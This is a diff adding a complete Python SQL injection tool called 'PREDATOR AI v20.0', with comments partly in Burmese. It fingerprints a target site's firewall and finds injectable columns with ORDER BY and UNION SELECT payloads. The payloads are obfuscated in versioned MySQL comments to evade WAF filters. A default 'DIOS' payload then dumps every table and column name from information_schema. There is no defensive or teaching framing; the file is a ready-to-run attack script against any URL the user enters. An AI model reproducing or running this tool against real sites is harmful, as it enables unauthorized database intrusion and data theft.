@@ -1,0 +1,271 @@
+# -*- coding: utf-8 -*-
+import requests
+import re
+import sys
+import random
+import urllib3
+import hashlib
+import json
+import os
+import math
+from urllib.parse import urlparse, parse_qs, unquote, urlencode
+
+urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
+
+# ==========================================
+# [🧠 AI BRAIN ENGINE - JSON INTEGRATED]
+# ==========================================
+class SimpleMLOptimizer:
+    def __init__(self, filename="predator_v20_brain.json"):
+        self.filename = os.path.join(os.path.dirname(os.path.abspath(__file__)), filename)
+        self.input_size = 5 
+        self.hidden_size = 10
+        self.load_brain()
+
+    def sigmoid(self, x):
+        try: return 1 / (1 + math.exp(-max(min(x, 25), -25)))
+        except: return 0.0
+
+    def predict(self, features):
+        try:
+            hidden = [self.sigmoid(sum(features[i] * self.weights_ih[i][j] for i in range(self.input_size))) for j in range(self.hidden_size)]
+            prob = self.sigmoid(sum(hidden[k] * self.weights_ho[k] for k in range(self.hidden_size)))
+            return prob > 0.52
+        except: return False
+
+    def save_brain(self):
+        try:
+            with open(self.filename, 'w') as f:
+                json.dump({'ih': self.weights_ih, 'ho': self.weights_ho}, f)
+        except: pass
+
+    def load_brain(self):
+        if os.path.exists(self.filename):
+            try:
+                with open(self.filename, 'r') as f:
+                    data = json.load(f)
+                    self.weights_ih, self.weights_ho = data['ih'], data['ho']
+            except: self.init_new_brain()
+        else: self.init_new_brain()
+
+    def init_new_brain(self):
+        self.weights_ih = [[random.uniform(-0.5, 0.5) for _ in range(self.hidden_size)] for _ in range(self.input_size)]
+        self.weights_ho = [random.uniform(-0.5, 0.5) for _ in range(self.hidden_size)]
+
+# Global Brain Instance
+ml_brain = SimpleMLOptimizer()
+
+def get_headers():
+    ua_list = [
+        "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/123.0.0.0 Safari/537.36",
+        "Mozilla/5.0 (iPhone; CPU iPhone OS 17_4 like Mac OS X) Version/17.4 Mobile/15E148 Safari/604.1"
+    ]
+    return {'User-Agent': random.choice(ua_list)}
+
+def fingerprint_target(url):
+    print("\n🔍 [RECON] FINGERPRINTING TARGET...")
+    try:
+        res = requests.get(url, headers=get_headers(), verify=False, timeout=10)
+        server = res.headers.get('Server', 'Hidden')
+        waf = "No WAF detected"
+        h_str = str(res.headers).lower()
+        sigs = {"Cloudflare": "cf-ray", "Sucuri": "sucuri", "ModSecurity": "mod_security", "Akamai": "akamai"}
+        for name, sig in sigs.items():
+            if sig in h_str:
+                waf = f"⚠️ {name} WAF DETECTED!"
+                break
+        print(f"[+] Server  : {server}")
+        print(f"[+] Security: {waf}\n" + "-"*40)
+        return True
+    except Exception as e:
+        print(f"[!] Recon Error: {e}")
+        return False
+
+def is_column_error_fixed(res, orig_len, orig_text, mode="fast"):
+    current_len = len(res.text)
+    diff_val = orig_len - current_len
+    ratio = current_len / orig_len if orig_len > 0 else 0
+    
+    # --- AI Prediction Integration ---
+    # Features: [Time, Ratio, Error_KW, Status, Diff_Normalized]
+    error_keywords = ['sql syntax', 'mysql error', 'unknown column', 'syntax error']
+    has_error = 1.0 if any(kw in res.text.lower() for kw in error_keywords) else 0.0
+    status = 0.0 if res.status_code == 200 else 1.0
+    ai_features = [
+        min(res.elapsed.total_seconds() / 2.0, 1.0),
+        ratio,
+        has_error,
+        status,
+        min(abs(diff_val) / 1000, 1.0)
+    ]
+    ai_hit = ml_brain.predict(ai_features)
+
+    # ========== BASE METHODS (ဂိုဏ်းချုပ်ကြီးရဲ့ မူလ Logic များ) ==========
+    if res.status_code != 200: return True
+    if current_len < (orig_len * 0.85): return True
+    if diff_val > 800: return True
+    
+    text_lower = res.text.lower()
+    if any(kw in text_lower for kw in error_keywords): return True
+    
+    # AI ကပါ Error လို့ ထင်ရင်
+    if ai_hit: return True
+
+    if mode == "fast": return False
+    
+    # ========== NORMAL MODE ==========
+    if mode in ["normal", "accurate"]:
+        if res.elapsed.total_seconds() < 0.1 and current_len < 100: return True
+        curr_title = re.search(r'<title>(.*?)</title>', res.text, re.IGNORECASE)
+        if curr_title:
+            error_titles = ['404', '500', 'error', 'not found']
+            title_lower = curr_title.group(1).lower()
+            if any(et in title_lower for et in error_titles):
+                if 'home' not in title_lower and 'welcome' not in title_lower: return True
+
+    # ========== ACCURATE MODE ==========
+    if mode == "accurate":
+        if len(orig_text) > 1000 and len(res.text) > 1000:
+            orig_sample = orig_text[:500] + orig_text[-500:]
+            curr_sample = res.text[:500] + res.text[-500:]
+            orig_hash = hashlib.md5(orig_sample.encode()).hexdigest()
+            curr_hash = hashlib.md5(curr_sample.encode()).hexdigest()
+            if orig_hash != curr_hash and ratio < 0.85: return True
+        
+        orig_words = len(orig_text.split())
+        curr_words = len(res.text.split())
+        if orig_words > 0:
+            word_ratio = curr_words / orig_words
+            if word_ratio < 0.5 or word_ratio > 2.0: return True
+            
+    return False
+
+def predator_v20_fixed():
+    print("\n" + "="*85)
+    print("--- PREDATOR AI v20.0 (Brain Saving Enabled) ---")
+    print("--- [ Fast | Normal | Accurate ] ---")
+    print("="*85)
+
+    try:
+        target_url = input("[1] Target URL: ").strip()
+        if not fingerprint_target(target_url): return
+
+        parsed = urlparse(target_url)
+        params = {k: v[0] for k, v in parse_qs(parsed.query).items()}
+        base_path = target_url.split('?')[0]
+        if not params: return print("[!] Parameter မပါဘူးဗျ!")
+
+        for idx, key in enumerate(params.keys(), 1):
+            print(f"    {idx}. {key} ({params[key]})")
+        choice = int(input("\n[2] Select Parameter Index: ")) - 1
+        target_param = list(params.keys())[choice]
+
+        print("\n[3] Detection Mode:")
+        print("    1. Fast (4 methods) - Phone")
+        print("    2. Normal (6 methods) - Balanced")
+        print("    3. Accurate (8 methods) - PC")
+        
+        mode_choice = input("[?] Choose (1-3): ").strip() or "1"
+        mode_map = {"1": "fast", "2": "normal", "3": "accurate"}
+        detection_mode = mode_map.get(mode_choice, "fast")
+        
+        print(f"[*] Mode: {detection_mode.upper()}")
+
+        orig_res = requests.get(target_url, headers=get_headers(), verify=False)
+        orig_len = len(orig_res.text)
+        orig_text = orig_res.text
+        print(f"\n[*] Baseline: {orig_len} chars")
+
+        prefixes = ["' ", " ", "') ", '" ', '") ']
+        order_by_cmd = input("[?] Manual ORDER BY (Default: order by): ") or "order by"
+        
+        col_found = 0
+        winning_prefix = ""
+
+        print(f"\n[X] Hunting for Columns ({detection_mode.upper()} mode)...")
+        for pre in prefixes:
+            sys.stdout.write(f"\r[*] Testing Prefix: [{pre}]" + " "*10)
+            sys.stdout.flush()
+            for i in range(1, 31):
+                raw_payload = f"{pre} {order_by_cmd} {i}-- -".replace("  ", " ")
+                t_p = params.copy()
+                t_p[target_param] = f"{t_p[target_param]}{raw_payload}"
+                try:
+                    res = requests.get(base_path, params=t_p, headers=get_headers(), verify=False, timeout=10)
+                    if is_column_error_fixed(res, orig_len, orig_text, detection_mode):
+                        col_found = i - 1
+                        winning_prefix = pre
+                        break
+                except: break
+            if col_found > 0: break
+
+        if col_found <= 0: 
+            print("\n[!] ဘာမှမတွေ့ဘူး!")
+            return
+        
+        print(f"\n🎯 Target Acquired! Prefix: [{winning_prefix}] | Columns: {col_found}")
+
+        union_cmd = input(f"\n[?] Manual UNION (Default: union select): ") or "/**//*!50000UnIoN/**8**/*//**//*!50000SeLect/**8**/*/"
+        use_numbers = input("[?] Use numbers instead of NULL? (y/N): ").strip().lower() == 'y'
+        
+        found_holes = []
+        print("\n[🔍] Scanning for vulnerable columns...")
+        for i in range(1, col_found + 1):
+            sys.stdout.write(f"\r[*] Checking Column {i}/{col_found}...")
+            sys.stdout.flush()
+            cols = ["NULL"] * col_found
+            if use_numbers: cols[i-1] = str(i)
+            else: cols[i-1] = "0x5151515151"
+            
+            u_payload = f"/**//*!50000UnIoN/**8**/*//**//*!50000SeLect/**8**/*//**/{','.join(cols)}-- -"
+            u_p = params.copy()
+            u_p[target_param] = f"-{u_p[target_param]} {winning_prefix} {u_payload}"
+            
+            try:
+                r = requests.get(base_path, params=u_p, headers=get_headers(), verify=False, timeout=10)
+                if use_numbers:
+                    if str(i) in r.text: found_holes.append(i)
+                else:
+                    if "QQQQQ" in r.text: found_holes.append(i)
+            except: continue
+
+        if not found_holes: return print("\n[!] Hole မတွေ့ဘူး!")
+        print(f"\n✅ Vulnerable Columns: {found_holes}")
+        
+        target_col = int(input(f"[?] ဘယ် Column သုံးမလဲ ({found_holes}): ")) if len(found_holes) > 1 else found_holes[0]
+
+        print("\n" + "-"*40 + "\n💡 [DIOS DISPLAY MODE]\n" + "-"*40)
+        default_dios = "(/*!00024SeLeCt/**8**/*/(@x)/*!00024from/**8**/*/(/*!00024SeLeCt/**8**/*/(@x:=0x00),(SeLeCt(0)/*!From/**8**/*/(/*!00024information_schema.columns/**8**/*/)/*!00024where/**8**/*/(table_schema=database/*data*//**8*/())and(0x00)in(@x:=/*!00024coNcat/**8**/*/(@x,0x3c6c693e,/*!00024table_name/**8**/*/,0x3a3a,/*!00024column_name/**8**/*/)))) as x)"
+        dios_payload = input("[?] Manual DIOS (Enter to use default): ").strip() or default_dios
+        
+        final_cols = ["NULL"] * col_found
+        final_cols[target_col-1] = f"{dios_payload}"
+        final_attack = f"{winning_prefix.strip()} {union_cmd} {','.join(final_cols)} -- -".replace("  ", " ")
+        
+        final_params = params.copy()
+        final_params[target_param] = f"-{params[target_param]} {final_attack.strip()}"
+        
+        full_url = unquote(f"{base_path}?{urlencode(final_params)}")
+        print("\n" + "="*85 + f"\n[*] FINAL URL:\n{full_url}\n" + "="*85)
+
+        print("\n[*] Fetching Data...")
+        resp = requests.get(base_path, params=final_params, headers=get_headers(), verify=False)
+        content_match = re.search(r"::(.*?)::", resp.text, re.DOTALL)
+        
+        if content_match:
+            
+            ml_brain.save_brain()
+            raw_data = content_match.group(1).strip()
+            print("\n" + "="*20 + " [ DATA EXTRACTED ] " + "-"*20)
+            formatted_data = raw_data.replace('<li>', '\n').replace('::', ' :: ')
+            formatted_data = re.sub('<.*?>', '', formatted_data)
+            for line in formatted_data.split('\n'):
+                if line.strip(): print(f"[+] {line.strip()}")
+        else:
+            print("\n[!] No result found. URL ကို Browser မှာ ကိုယ်တိုင် စစ်ကြည့်ပါဗျာ :P ။")
+
+    except KeyboardInterrupt: print("\n[!] Cancelled.")
+    except Exception as e: print(f"\n[ERROR] {e}")
+
+if __name__ == "__main__":
+    predator_v20_fixed()
